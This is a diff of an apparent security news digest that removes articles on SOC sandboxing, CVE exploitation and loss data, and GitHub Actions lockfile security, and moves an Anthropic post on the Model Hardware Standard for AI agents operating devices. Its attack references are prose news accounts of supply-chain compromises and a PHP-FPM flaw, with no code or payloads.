 ### [Why cybersecurity is becoming a business priority for Middle East SMEs](https://news.google.com/rss/articles/CBMipAFBVV95cUxPOEhrSTZpekdpaEFnd0QtOFFiQXM2UGZhNjRZdkw0aG93VG1IQ2RIcGR0THBMTEF6dzdYRjduc3BvU0RORkxiZ0hZNHZKQzhzVFNYVzlMd2NpalJwZ3VUVmh3LWVxWldqY1BWYUUxZDlPakxnQTR6emEzVVlkNEI2dHZvODNibDBNX3BzSHJCSVFzaDZ0ZXo1QklpX0V5TU9ZX2Rxdg?oc=5)
 2026-12-17 · Google News: PwC · PwC
 Evidence: aggregator · aggregator only · no text
@@ -2574,322 +3518,6 @@ CVE-2026-129289, according to security researcher Aviral Srivastava, is a decade
 "An attacker sends an HTTP request containing data that PHP doesn't completely consume," Srivastava said. "Under certain conditions, when the backend connection is reused, PHP-FPM interprets the leftover bytes as an entirely new FastCGI request."
 
 "That forged request can manipulate PHP configuration, bypass front-end routing restrictions, and execute attacker-controlled PHP code with the privileges of the PHP-FPM worker."
-
-### [Product showcase: ANY.RUN helps SOCs triage and respond to more threats with same resources](https://www.helpnetsecurity.com/2026/12/17/product-showcase-any-run-interactive-sandbox/)
-2026-12-17 · Help Net Security
-Evidence: press · single source · full text
-
-> RUN combines interactive malware analysis with real-world threat intelligence to help SOCs accelerate investigations, improve detection coverage, and make better use of existing...
-
-Growing malware and phishing workloads present security leaders with a difficult question: How can their SOC handle more threats without continually expanding resources?
-
-Analysts spend considerable time validating threats, enriching indicators, and correlating evidence across disconnected tools. Growing alert queues, unnecessary escalations, and longer response times increase organizational exposure while leaving less capacity for proactive defense.
-
-ANY.RUN combines interactive malware analysis with real-world threat intelligence to help SOCs accelerate investigations, improve detection coverage, and make better use of existing resources.
-
-Reducing investigation bottlenecks with connected threat intelligence
-
-A common source of inefficiency in SOC operations is the gap between detecting malicious activity and obtaining enough context to act on it.
-
-An analyst may establish that a file is malicious but still need to determine whether colleagues have investigated similar activity, which indicators are associated with the threat, and whether it is part of a wider campaign.
-
-ANY.RUN bridges this gap by giving analysts access to behavioral evidence and relevant threat intelligence within a single investigation workflow.
-
-The cloud-based Interactive Sandbox enables analysts to examine suspicious files and URLs, interact with threats inside isolated virtual machines, and observe their behavior in real time. Automated detection and evidence collection simplify threat validation, while threat intelligence provides broader context.
-
-Season’s Greetings-related phishing attack detonated in ANY.RUN’s Sandbox
-
-Related Threat Context (also known as Related analyses), a powerful new capability available to ANY.RUN’s enterprise customers, extends visibility beyond individual sandbox analyses by revealing connections to previously investigated threats.
-
-Related Threat Context (Related analyses) available directly in the Interactive Sandbox
-
-For each detected indicator of compromise (IOC), analysts can access relevant findings from past team investigations, industry-related analyses, and ANY.RUN’s global threat intelligence database.
-
-Malicious IOCs related to the selected domain
-
-Instead of manually correlating evidence across multiple sources, analysts can identify existing connections and pivot directly to Threat Intelligence Lookup (TI Lookup) to investigate related threats and uncover additional indicators.
-
-Uncovering additional threat context in ANY.RUN’s TI Lookup
-
-This capability helps SOC leaders reduce redundant investigation tasks, accelerate decision-making, and improve knowledge sharing across teams and shifts while maintaining consistent investigation quality.
-
-Free up senior analysts for critical threats, reducing Tier 1 to Tier 2 escalations by 30%.
-
-Maximize SOC efficiency
-
-Accelerating SOC operations from detection to threat hunting
-
-Combining interactive malware analysis with threat intelligence supports four core SOC functions: monitoring, triage, incident response, and threat hunting. Improving these workflows helps security leaders address detection gaps and allocate resources more effectively as investigation demands grow.
-
-Monitoring: Closing detection gaps with existing resources
-
-Security teams invest considerable resources in SIEM, EDR, and other detection solutions. However, their effectiveness also depends on the relevance and freshness of available threat data.
-
-Outdated intelligence can leave detection gaps, while indicators without sufficient context create additional verification work for analysts.
-
-ANY.RUN’s Threat Intelligence Feeds provide continuously updated malicious IP addresses, domains, and URLs extracted and validated through real-world sandbox investigations, with associated behavioral evidence available for further verification.
-
-ANY.RUN’s TI Feeds provide verified IOCs for faster detection and automated enrichment
-
-The feeds integrate with existing security infrastructure through APIs, STIX/TAXII, and dedicated connectors, supporting automated detection and enrichment.
-
-According to ANY.RUN’s internal research, up to 30% of unique malicious IOCs identified in analyzed sandbox sessions were already available in its Threat Intelligence Feeds.
-
-Access to this intelligence helps organizations identify and block known malicious activity earlier, potentially preventing some threats from reaching the manual investigation stage. Security leaders can get more value from existing detection infrastructure while reducing pressure on analysts.
-
-Triage: Reducing alert backlogs and unnecessary escalations
-
-Tier 1 analysts often need to assess suspicious emails, files, and URLs with limited information. Insufficient evidence can lead to unnecessary escalations, creating bottlenecks and diverting experienced specialists from complex incidents.
-
-Interactive sandboxing helps analysts establish reliable verdicts by examining suspicious content in a controlled environment. Automated IOC extraction, behavioral detection, and MITRE ATT&CK mapping reduce manual evidence collection.
-
-Available in ANY.RUN’s Sandbox, Tier 1 Reports further accelerate triage by providing AI-generated summaries of malicious activity and actionable recommendations. This helps analysts quickly understand threats and determine appropriate next steps without extensive manual analysis.
-
-A fragment of ANY.RUN’s Tier 1 Report with AI-generated summary and recommendations
-
-With Related Threat Context, analysts can also draw on previous investigation findings to determine whether a threat requires deeper examination or whether existing intelligence supports a decision.
-
-Faster triage and fewer unnecessary escalations help SOC and MSSP managers optimize resource allocation, maintain consistent investigation quality, and free up senior analysts to focus on complex incidents.
-
-Response: Accelerating containment and limiting business impact
-
-Once malicious activity has been confirmed, analysts need to assess its potential impact and determine appropriate containment measures. Gathering evidence across disconnected tools can delay these decisions and prolong organizational exposure.
-
-Combining behavioral evidence with relevant threat intelligence helps response teams prioritize malicious indicators, identify potentially affected systems, and determine where containment efforts should be focused.
-
-When investigating a suspicious domain, for example, analysts can examine associated sandbox sessions and uncover additional indicators to check against their organization’s network activity, helping establish whether the incident extends beyond the initial detection.
-
-Shorter response cycles help SOCs manage growing investigation workloads, meet service commitments, and minimize the operational and financial consequences of security incidents.
-
-Threat hunting: Uncovering threats beyond existing alerts
-
-When analysts spend most of their time responding to alerts, proactive threat hunting becomes difficult to sustain. Identifying relevant starting points across large volumes of security data presents an additional challenge.
-
-Threat Intelligence Lookup allows analysts to investigate connections between threats using conventional IOCs and behavioral artifacts, including file hashes, registry entries, and process activity.
-
-Discovering malicious infrastructure related to SkyW4lker
-
-These connections help hunters develop hypotheses, assess potential exposure, and identify gaps in existing detection rules.
-
-Using Threat Intelligence Lookup, analysts can uncover up to 24 times more IOCs per case, providing additional evidence for investigation and detection engineering.
-
-Threat Intelligence Reports complement this process with expert research into active malware and phishing campaigns. Technical findings and hunting queries help teams prioritize relevant threats without spending additional time assembling intelligence from multiple sources.
-
-Together, these capabilities help SOCs extend their visibility beyond existing alerts and make proactive defense a more consistent part of security operations.
-
-Speed up your SOC’s incident response and reduce MTTR by 21 minutes per case.
-
-Streamline investigations
-
-Turning global threat intelligence into an early warning advantage
-
-An individual SOC sees only a fraction of the global threat landscape. A campaign unfamiliar to one organization may have already been investigated by security teams elsewhere.
-
-ANY.RUN’s intelligence draws on a global community of cybersecurity professionals across more than 16,000 organizations. Real-world malware and phishing investigations continuously enrich its knowledge base, strengthening sandbox detection and providing actionable threat intelligence.
-
-Related Threat Context brings this collective knowledge directly into investigations, reducing manual research time.
-
-For example, findings from earlier phishing campaigns targeting financial institutions can help other SOCs identify malicious infrastructure, assess detection coverage, and prepare defenses before encountering the same threats.
-
-This collective intelligence enables security leaders to anticipate emerging threats, inform detection and hunting priorities, and assess risks without relying solely on internally observed incidents.
-
-Beyond industry averages: What 74,000 investigations reveal about security priorities
-
-Industry-wide threat trends are useful for developing security strategies, but they may not accurately reflect the investigation demands facing an individual SOC.
-
-A case study involving 74,086 sandbox analyses conducted by a financial organization over one quarter illustrates these differences.
-
-The organization achieved a median sandbox detection time of 15.1 seconds, compared with a banking-sector median of 16.9 seconds. Its investigations also revealed 19 distinct malware families, placing it among the top 1% of sector peers in observed malware diversity.
-
-The most notable difference concerned threat composition. Malicious code accounted for 74.8% of the organization’s analyzed threats, while phishing represented 88.9% of threats across the wider banking dataset.
-
-For CISOs and SOC leaders, these differences highlight the limitations of relying solely on industry-wide trends. Security leaders using banking-sector averages, for example, could underestimate the malware investigation expertise required within their own organization.
-
-Top 10 malware families targeting the banking sector — ANY.RUN data
-
-Drawing on real-world investigations across multiple sectors, ANY.RUN can also share up-to-date industry-specific threat insights upon request, supporting risk assessments, detection planning, analyst training, and more informed security investments.
-
-Here are some examples of what you can track and measure with ANY.RUN:
-
-Conclusion: Building SOC capacity for proactive defense
-
-As malware and phishing workloads grow, security leaders need to balance operational efficiency with proactive defense. Faster investigations, fewer unnecessary escalations, and earlier visibility into emerging threats help SOCs manage increasing workloads without expanding resources.
-
-By combining interactive malware analysis with real-world threat intelligence, ANY.RUN helps security leaders maximize existing investments, strengthen detection and response, and allocate resources according to the threats most relevant to their organizations.
-
-### [Omri Hurwitz Media surpasses 90 active cybersecurity clients as it redefines technology PR](https://www.helpnetsecurity.com/2026/12/17/omri-hurwitz-media-cybersecurity-pr-clients/)
-2026-12-17 · Help Net Security
-Evidence: press · single source · full text
-
-> OHM also specializes in cybersecurity research communications, working with security researchers to bring vulnerability discoveries, emerging attack techniques and threat...
-
-Omri Hurwitz Media (OHM), a technology PR and media firm, has surpassed 90 active cybersecurity retainer clients, marking a significant milestone in the company’s efforts to redefine how cybersecurity companies build visibility, credibility and market influence.
-
-Founded and led by entrepreneur Omri Hurwitz, the firm has developed what it calls Modern PR, an integrated communications model that combines earned media, proprietary media assets, executive thought leadership, broadcast media, digital amplification and data-driven distribution.
-
-The model is designed to transform media coverage into a measurable, scalable engine for market visibility and brand authority.
-
-“We are building a media and technology company, with data at the core of our decision-making, distribution strategies and performance measurement,” said Hurwitz. “Our focus is on engineering measurable results, understanding what drives market influence and continuously optimizing how cybersecurity companies reach their audiences.”
-
-Building media infrastructure for the cybersecurity industry
-
-With a portfolio spanning emerging startups and multibillion-dollar cybersecurity companies, OHM operates across cloud security, identity security, application security, AI security, threat intelligence and security operations.
-
-The firm has invested in developing its own media and distribution ecosystem, as well as combining relationships with Tier 1 established technology publications, proprietary media properties, television broadcasts and digital amplification networks.
-
-OHM also specializes in cybersecurity research communications, working with security researchers to bring vulnerability discoveries, emerging attack techniques and threat intelligence findings to global audiences.
-
-Turning data into media performance
-
-A central component of OHM’s Modern PR model is the use of data-driven insights to inform campaign strategy, identify emerging industry narratives, optimize distribution and measure communications performance.
-
-The firm analyzes media visibility, audience engagement, coverage patterns and amplification performance to better understand how cybersecurity stories gain traction and generate sustained market exposure.
-
-These insights inform its communications strategies, creating a continuous feedback loop between campaign execution, performance analysis and optimization.
-
-“Every campaign generates intelligence that can inform the next one. The more data we collect, the better we can understand how information travels, what captures attention and what creates lasting impact,” Hurwitz said. “We are building a business where media, technology and data reinforce one another.”
-
-Redefining technology PR for the AI era
-
-As artificial intelligence transforms how enterprise buyers discover and evaluate cybersecurity vendors, Hurwitz sees an opportunity to redefine the role of public relations within the technology industry.
-
-The company views authoritative media coverage, search visibility, AI-powered discovery and executive thought leadership as increasingly interconnected components of brand building.
-
-“Cybersecurity companies are competing for attention across publications, social platforms, search engines and AI-generated answers,” Hurwitz said. “We are building the media infrastructure, distribution capabilities and analytical intelligence to help them establish influence across that entire ecosystem.”
-
-### [CVEs have doubled this year, but the Vulnpocalypse hasn’t arrived](https://www.helpnetsecurity.com/2026/12/17/cve-exploited-vulnerabilities-2026/)
-2026-12-17 · Help Net Security
-Evidence: press · single source · full text
-
-> “That would mean more CVEs being exploited, attackers exploiting them much faster after patches become available, and a corresponding increase in financial losses tied to those...
-
-Root Evidence went looking for the software vulnerabilities that have cost companies money, and it came back with a short list. Of the 409,080 flaws published as CVEs, the ID numbers given to publicly known bugs, 625 turn up in cyber insurance loss records.
-
-The security company calls them FIREs, short for Financial Risk Exposures. More than half sit in three places: VPNs and firewalls, business applications and web servers, and the tools IT teams use to move files and manage machines remotely.
-
-Researchers were checking on the “Vulnpocalypse,” the prediction that AI would unleash a flood of new flaws, attackers would pounce on them faster, and companies would pay for it. The flood showed up. About twice as many CVEs have been published this year as in all of 2025. The costly ones have only crept up, from 62 newly exploited in 2023 to 77 in 2025. This year’s count is still coming in, because insurance records run late.
-
-Adversaries can pick any published CVE. The KEVs record only a small fraction as exploited, and far fewer led to financial loss (Source: Root Evidence)
-
-The kid with the rocks
-
-So what would a real Vulnpocalypse look like?
-
-“We would need to see a sustained, significant change in the patterns we’ve tracked so far,” Jeremiah Grossman, CEO of Root Evidence, told Help Net Security. “That would mean more CVEs being exploited, attackers exploiting them much faster after patches become available, and a corresponding increase in financial losses tied to those vulnerabilities.”
-
-“We’re not seeing that today,” he added.
-
-Things are hardly quiet. Grossman said AI-driven tools are turning up weaknesses in older websites and web apps. Attackers often seem to grab data, he said, but without much downtime or a big bill.
-
-“Think of it this way: imagine a kid comes by your house every day and throws a rock through your window,” he said. “You have to keep fixing the window. That costs you time and money, and eventually it gets frustrating. But the kid isn’t necessarily stealing anything or causing the kind of financial damage that would fundamentally affect your business.”
-
-Patch this week
-
-Say a vendor ships a fix today. How long have you got?
-
-Root Evidence went back over 217 FIREs patched between 2021 and late 2024 to find out. Teams that patched within a week would have beaten the first recorded attack a little more than half the time. Teams that waited 90 days would have managed it less than a third of the time. Even those odds are a best case, because an attack can start well before it gets recorded.
-
-Sometimes speed won’t save you. About a third of the time, attackers were already at work by the day the patch came out. For those, the company suggests taking exposed systems off the internet where you can and watching the rest closely.
-
-Attackers don’t seem to be getting faster, at least through 2025. This year’s numbers look worse, but the flaws that get hit quickly are also the first to reach insurance records, so it’s too early to read much into them.
-
-The usual lists have blind spots
-
-Public lists of exploited vulnerabilities, including the one run by CISA, the U.S. cybersecurity agency, tell you an attacker showed up. They don’t tell you whether it cost anyone money. And 92 FIREs are missing from all nine of the lists Root Evidence follows.
-
-Grossman would like insurers and government agencies to look at losses too, alongside what they already use.
-
-“Insurance claims take time to develop, and many breaches never result in an insured financial loss,” he said. “But when we combine evidence of exploitation with evidence of actual financial impact, we get a much clearer picture of which vulnerabilities deserve attention and why.”
-
-What the records can’t say
-
-Root Evidence’s data covers roughly 20% of U.S. cyber insurance claims, and it doesn’t show how much each loss cost. A flaw that isn’t on the list may still have hurt someone. The company also holds these records itself, so it has a stake in telling people to patch FIREs first.
-
-Then there’s the wait. “We won’t see a sudden increase immediately, and attacks that don’t produce significant financial losses may never appear in insurance claims at all,” Grossman said. If a surge began this fall, the paperwork may still be in the mail.
-
-Free tool: GitGuardian’s GitHub Security Audit
-
-### [Your build pipeline is someone else’s code: What a CI lockfile fixes and what it leaves to you](https://www.helpnetsecurity.com/2026/12/17/github-actions-workflow-security/)
-2026-12-17 · Help Net Security
-Evidence: press · single source · full text
-
-> Datadog’s 2026 State of DevSecOps report found that 71% of organizations never pin any of their actions to a commit hash, and only 4% pin all of the ones they take from the...
-
-On March 14, 2025, the release tags of a widely used GitHub Action were repointed to a single malicious commit. Any pipeline that referred to the action by version ran the new code on its next build. That code read secrets out of the build runner’s memory and printed them into the build log. One analysis later counted 218 repositories that leaked secrets this way. In May 2026 the same move hit two more actions, and on one of them 53 tags were rewritten in a little over three minutes.
-
-The defense has been in the documentation for years: refer to the exact commit you reviewed, not to a name that can move. Hardly anyone does. Datadog’s 2026 State of DevSecOps report found that 71% of organizations never pin any of their actions to a commit hash, and only 4% pin all of the ones they take from the marketplace. When researchers asked developers why, the most common answers were that it seemed unnecessary and that it cost too much to maintain.
-
-In October 2026 GitHub made the second answer much weaker. Workflow lockfiles record the commit behind every action a workflow uses, including the actions those actions call, and the runner executes the recorded commit even if the tag moves afterward.
-
-I lead the engineering team for Dependabot at GitHub. I don’t work on Actions, and this isn’t a product tour. But a lock that never moves is only a slower way to fall behind on fixes, so something has to move it, and in most repositories that something will be an update bot. Actions and my team shipped Dependabot’s side of that this year, in the open. The details are GitHub’s, but any CI system that lets a pipeline pull in someone else’s step by name has the same shape.
-
-A lock records a decision. It doesn’t make one
-
-A lockfile answers one question: what will run. It says nothing about whether that code deserves to run. GitHub’s own announcement says as much and tells you to review a dependency before you lock it.
-
-So the day you create the lock matters. The lock tool resolves only the references the lock doesn’t already hold. Lock for the first time while a tag points at a bad commit and you’ve faithfully recorded the bad commit. Its troubleshooting guide makes the same point from the other side: delete the lockfile to get past an error, and every reference is resolved again to whatever it points at today, with a moved tag accepted in silence.
-
-That moves the security work. With floating tags the risk was continuous and invisible. With a lock it arrives as separate, visible events: the first lock, and every change to it afterward. Those events are now the control.
-
-What an update bot must refuse to do
-
-Once a bot may rewrite the lock, the bot is part of the control. Adding that support meant deciding where Dependabot stops, and the same lines are worth drawing for any automation you point at a lock. They’re readable in the public source.
-
-It doesn’t make the first decision. Dependabot updates workflows that are already in the lock and never adds one. Putting a workflow under the lock stays a human act.
-
-It doesn’t settle an argument about history. If the lock tool reports that a locked commit is no longer in the action’s upstream history, or that the commit locked for a release tag isn’t the commit that tag points at, Dependabot stops and reports the dependency as unresolvable instead of opening a pull request. The tool has an override for accepting a moved commit once a person has looked into why it moved. Its documentation says not to use that in automation, and Dependabot doesn’t.
-
-It doesn’t write half a lock. If any action in the chain can’t be resolved, nothing is written.
-
-And it stays in its lane. Only the workflows an update reaches are locked again, so the diff a reviewer opens is the diff the update caused.
-
-The update is the new attack surface
-
-None of that makes an update safe. It makes it reviewable, and here’s the trouble: the pull request swaps one 40-character hash for another. Nobody can review a hash.
-
-What can be reviewed is everything around the hash: the source diff between the two commits, the release notes, who published the release and how long ago. Unless an update fixes something you’re exposed to, there’s rarely a reason to take it the day it appears. By default the lock tool itself flags a tag released in the last three days.
-
-Two checks deserve a place on the list because they’re so unintuitive. A commit hash can be fetched through a repository’s name even when the commit exists only in somebody’s fork of it. Chainguard documented these imposter commits in 2023, and the May 2026 attack used them. GitHub’s lockfile documentation says such a commit is rejected when the workflow runs. If you pin by hand, that check is yours. The second: the lock tool’s README says a lock change that moves a floating reference such as v4 back to an older commit in its history isn’t detected. Read lock diffs, or lock exact release tags.
-
-Your scanner may go quiet when you pin
-
-Advisories for CI actions are written against versions. A reference that is only a hash may match nothing. GitHub’s documentation is explicit about this for my own team’s product: Dependabot raises alerts for vulnerable actions that are referenced by semantic version, and not for actions pinned to a commit hash.
-
-Whatever tool you use, test it: pin an action version that has a published advisory in a scratch repository and see whether anything fires. And keep the version next to the hash, so people and tools can still tell what it is.
-
-The lock stops at the edge of the action
-
-The lockfile covers action code. By GitHub’s documentation it doesn’t lock reusable workflows called from another repository, and it doesn’t control a workflow’s inputs, its secrets, or the image the runner starts from. Container images aren’t locked either. An image referred to by tag, whether in a step, a job container, a service or a Docker-based action, can change without one line of the lock changing.
-
-Nor can any lock see what an action fetches while it runs: a binary downloaded from a release page, an install script piped into a shell. Each is a floating reference one level down. Read the actions you depend on the way you’d read a package’s install script, and prefer the ones that pin their own downloads and images by digest.
-
-Most pipeline compromises don’t need a third-party action
-
-In August 2025 the Nx build system was compromised through one of its own workflows. It ran on a trigger that gives pull requests from strangers a privileged context, and it passed the pull request’s title to a shell without cleaning it. The attacker walked from there to the project’s npm publishing token.
-
-The following week, GitGuardian reported the GhostAction campaign: stolen maintainer accounts were used to push a new workflow file into 817 repositories, and it sent 3,325 secrets to a server the attacker controlled. No lock would have noticed either one.
-
-The controls here are older and duller. A read-only default token, with write access granted job by job. No secrets on any trigger that outsiders can fire. GitHub announced that from December 2, 2026 it blocks the trigger involved in the Nx case by default in public repositories. A default doesn’t audit the workflows you already have.
-
-Before you call the pipeline locked
-
-Lock, or pin to a full commit hash where you can’t. Start with the workflows that hold publishing credentials.
-
-Verify the lock on every pull request, not only when the workflow runs.
-
-Decide who reviews a lock change and what they look at. Approving the hash isn’t a review.
-
-Never let automation accept a moved tag and never fix a lock by deleting it. Restore it from version control and read what changed.
-
-Give non-urgent updates a few days. Take security fixes at once.
-
-Confirm your scanner still matches advisories against pinned references.
-
-List what your actions download and which images they run, and pin or replace whatever floats.
-
-Set the default token to read-only and search your workflows for triggers that outsiders can fire.
-
-The lock is worth having. It turns a risk you couldn’t see into a list of changes you can. What it can’t do is read that list for you.
 
 ### [Best Firewall Solutions for Small Businesses: Top 10 Ranked & Compared (2027)](https://news.google.com/rss/articles/CBMimwFBVV95cUxPM1pWbnpHeFFSZmkzQzdwUTNrU0xsYkM2VWFNU3FnOXBtc2VDYzl0X1JQVVZhSm1NQnBQcDFCTDRhWEVLTllEakktbG5hQ2NKZjZCNkpOQ0NNR2Iwc2FwYlhmV1FpZkV5NDVybXNDQWhINDE5SVUyQTNmLTg5MEdKZkNiTmx4U2xNeVNEa3BsUjltMlQ3SXRycFA1WdIBoAFBVV95cUxQR2h3a3NPN1FnRzRodDdiR3ZDOVlsTDJxQ3dGQ2diQTJONGZQbW5ELVlZcGdfZmJUcFI0MUpDdmNULWhCYVIwSVBtcTF6SzZtYVB2cUNEdHoyMUhPTTRvZndHS255MnRRZ25iNEIzV3VSWjdXTWEyTTNCMmw1OGxWTXpybDZEd3hKekt4T0pVcHpXWEdxODVIbDdXNzZOUTJ0?oc=5)
 2026-12-17 · Google News: SonicWall · SonicWall
@@ -4769,8 +5397,8 @@ Start 2027 with a plan
 
 Register here for our live webinar on January 13, where you can learn how to actually scale MDR across your customer base and keep up with today’s AI-driven threat landscape.
 
-### [The best of Cyber Defense Summit 2026, now on demand](https://news.google.com/rss/articles/CBMirAFBVV95cUxQTTN4UWNFbVpDUmwxcEZsWmV3ZE5vS1IzdGo0cF9GZVNkd25UTFFuMTlJbDdRRmJxZk03NGlNYUY4elZhZk1HOHpfNjhrYkZ1ckUxdjhVQzNXRkFkU3piN2NoQTNxNWxCeW9OMXhoZldYLVlUTG9PZWFjeXRYSUpfUXJuX1VlUWlKU1diUmg1MEhsb3lDYWhfYmpQc2RibVFydnoyMkwtUDl5em5q?oc=5)
-2026-12-16 · Google News: Trellix · Trellix
+### [Optiv - Making Cybersecurity Work Together](https://news.google.com/rss/articles/CBMiPkFVX3lxTE4yQTBfMEhiVkxCdTRDTGd2Q2IxdGRPVTRGckpSdkxScUZMSUtnNFhua3lzNXFlVm1YMS03OFRB?oc=5)
+2026-12-16 · Google News: Optiv · Optiv
 Evidence: aggregator · aggregator only · no text
 
 ### [Rhys Arkins Joins Socket as Head of Product, Autonomous Remediation](https://socket.dev/blog/rhys-arkins-joins-socket?utm_medium=feed)
@@ -5618,7 +6246,7 @@ December 4, 2026
 CISA 2030: From Cyber Compliance to Mission Resilience
 
 ### [A year in milliseconds: 2026 Radar Year in Review](https://blog.cloudflare.com/radar-2026-year-in-review/)
-2026-12-16 · Cloudflare Security · Cloudflare
+2026-12-16 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
 
 > A surge only counted if it was truly global, meaning no single site could drive more than half of the extra traffic, and traffic had to rise even outside the two countries...
@@ -7101,10 +7729,6 @@ Amy Ciminnisi 35:04
 
 Yeah. And you know, you can you can stay in touch and in contact with those people, you know, like there are so many communities out there that are specifically for um, you know people, uh defenders to connect and you know support one another. So try and try and find some of those. Um and yeah, you're right, Craig. Appreciate it. All right. Well, thank you both so much for joining me. This is a longer episode today, but I really, really hope that it helps some people. We will be back in the new year with another episode. Please, please take care of yourselves. Um, thank you so much for everything that you are doing to protect your teams, protect your people. Have a wonderful holiday if you celebrate, and we'll see you in the new year. Stay safe out there.
 
-### [Security Is a Promise, Not a Feature: From Secure by Design to Secure by Default](https://news.google.com/rss/articles/CBMiswFBVV95cUxONXhNRGkwUWVmUjFKQmF4bVRGQ19SRGxWT05UR2JOTGpFSmQ3SFRPOFktUlRTejVrdTBjQmctYlcyRWg2Y3NFWTJtdTAxZ0xsQ3ZNeTFKbFZFblZ0UzZFNTdYNGgwTXUtS1ZFUHFCcmt0UXFLcTVrWFF1Y0RuY2VGUVdWSFNhLXR4N29FYXZKaXVBTEZCU2cybXhNb2hmVmk4enVDOXk1WWdfUVdDUkF1VGlwZw?oc=5)
-2026-12-16 · Google News: SonicWall · SonicWall
-Evidence: aggregator · aggregator only · no text
-
 ### [Some RIPE Atlas location reports have been off the map for years](https://www.theregister.com/networks/2026/12/16/some-ripe-atlas-location-reports-have-been-off-the-map-for-years/5316927)
 2026-12-16 · The Register Security
 Evidence: press · single source · full text
@@ -7292,36 +7916,6 @@ What decision would your team be afraid to make without you? Tell us in the comm
 Russell Eubanks
 
 (c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
-
-### [Advancing the Model Hardware Standard with Arm](https://www.anthropic.com/news/model-hardware-standard-arm)
-2026-12-16 · Anthropic News
-Evidence: first-party · single source · full text
-
-> As a leading co-developer of MHS, Arm has also helped build the standard’s networking features and is working with its hardware and cloud partners as they adopt MHS
-
-For the past year, Anthropic and HHMI Janelia Research Campus have been working with the compute platform company Arm to bring the Model Hardware Standard (MHS) to a wider range of equipment, from sensors to robots. MHS is a specification that allows AI agents to safely operate physical devices. As a leading co-developer of MHS, Arm has also helped build the standard’s networking features and is working with its hardware and cloud partners as they adopt MHS.
-
-Making physical devices accessible to AI agents
-
-MHS, currently in research preview, lets agents control different devices from a single interface, with safety limits set for each device. Companies across the life sciences, advanced manufacturing, robotics, aerospace, and more use it to let AI agents connect to and operate their equipment.
-
-Arm has helped take MHS from single devices to large fleets, so authorized agents can find and operate many devices across a network. On a factory floor, for instance, an agent can coordinate robots and cameras from different manufacturers. Arm’s work also extends to devices with limited memory and power. For example, MHS can run on the chip inside a temperature sensor so an agent can take readings without needing a separate computer to relay them.
-
-Expanding the types of devices agents can operate
-
-Over the past several months, Anthropic and Arm have been working with hardware vendors and cloud providers to integrate MHS into their products. Here are a few examples:
-
-Chips: Infineon is making its chips compatible with MHS, and NXP Semiconductors is exploring how to build the standard into the AI software it provides to device makers.
-
-Robots: Universal Robots, a maker of collaborative robot arms used in factories, has used MHS to let AI agents program its robots, with each robot’s own safety limits in place. It is working toward making MHS available in the software its customers use to run their robots.
-
-Cloud computing: AWS is adding MHS support to Strands Agents, its open-source toolkit for building AI agents, so businesses can connect their agents to robots and factory machines. Oracle is exploring how MHS could let agents running on its cloud platform coordinate robots in data centers and automated labs.
-
-To get a sense of what agents can do with MHS, read our case studies, where researchers share how they worked with Claude on projects in fields such as drug discovery, neuroscience, and quantum computing. You can also learn about the companies bringing MHS to their products in Arm’s announcement.
-
-Going forward
-
-During the research preview, we’re testing and refining MHS with partners. Together with Arm and HHMI Janelia, we’re preparing to make the standard open source so anyone building hardware can connect their devices to AI agents. We’ll have more to share soon.
 
 ### [Rethinking Claude Code best practices](https://claude.dev/blog/rethinking-claude-code-best-practices/)
 2026-12-16 · Claude Blog · Anthropic
@@ -7552,6 +8146,36 @@ Getting started
 Admins can install the add-ins from the Microsoft 365 admin center. There's one listing for Excel, PowerPoint, and Word (opens in new tab) and another for Outlook. For help planning a rollout, talk to sales (opens in new tab).
 
 Customers who run Claude through Amazon Bedrock, Google Cloud Vertex AI, Microsoft Foundry, or their own gateway can now manage the add-ins from the Enterprise Admin Console (opens in new tab) (beta).
+
+### [Advancing the Model Hardware Standard with Arm](https://www.anthropic.com/news/model-hardware-standard-arm)
+2026-12-16 · Anthropic News
+Evidence: first-party · single source · full text
+
+> As a leading co-developer of MHS, Arm has also helped build the standard’s networking features and is working with its hardware and cloud partners as they adopt MHS
+
+For the past year, Anthropic and HHMI Janelia Research Campus have been working with the compute platform company Arm to bring the Model Hardware Standard (MHS) to a wider range of equipment, from sensors to robots. MHS is a specification that allows AI agents to safely operate physical devices. As a leading co-developer of MHS, Arm has also helped build the standard’s networking features and is working with its hardware and cloud partners as they adopt MHS.
+
+Making physical devices accessible to AI agents
+
+MHS, currently in research preview, lets agents control different devices from a single interface, with safety limits set for each device. Companies across the life sciences, advanced manufacturing, robotics, aerospace, and more use it to let AI agents connect to and operate their equipment.
+
+Arm has helped take MHS from single devices to large fleets, so authorized agents can find and operate many devices across a network. On a factory floor, for instance, an agent can coordinate robots and cameras from different manufacturers. Arm’s work also extends to devices with limited memory and power. For example, MHS can run on the chip inside a temperature sensor so an agent can take readings without needing a separate computer to relay them.
+
+Expanding the types of devices agents can operate
+
+Over the past several months, Anthropic and Arm have been working with hardware vendors and cloud providers to integrate MHS into their products. Here are a few examples:
+
+Chips: Infineon is making its chips compatible with MHS, and NXP Semiconductors is exploring how to build the standard into the AI software it provides to device makers.
+
+Robots: Universal Robots, a maker of collaborative robot arms used in factories, has used MHS to let AI agents program its robots, with each robot’s own safety limits in place. It is working toward making MHS available in the software its customers use to run their robots.
+
+Cloud computing: AWS is adding MHS support to Strands Agents, its open-source toolkit for building AI agents, so businesses can connect their agents to robots and factory machines. Oracle is exploring how MHS could let agents running on its cloud platform coordinate robots in data centers and automated labs.
+
+To get a sense of what agents can do with MHS, read our case studies, where researchers share how they worked with Claude on projects in fields such as drug discovery, neuroscience, and quantum computing. You can also learn about the companies bringing MHS to their products in Arm’s announcement.
+
+Going forward
+
+During the research preview, we’re testing and refining MHS with partners. Together with Arm and HHMI Janelia, we’re preparing to make the standard open source so anyone building hardware can connect their devices to AI agents. We’ll have more to share soon.
 
 ### [How Deutsche Telekom turns conversation into connection](https://openai.com/business/customer-stories/deutsche-telekom-iaw)
 2026-12-16 · OpenAI Blog
@@ -8162,10 +8786,6 @@ Evidence: press · single source · full text
 > The features were announced in September to help wearers recall details from conversations
 
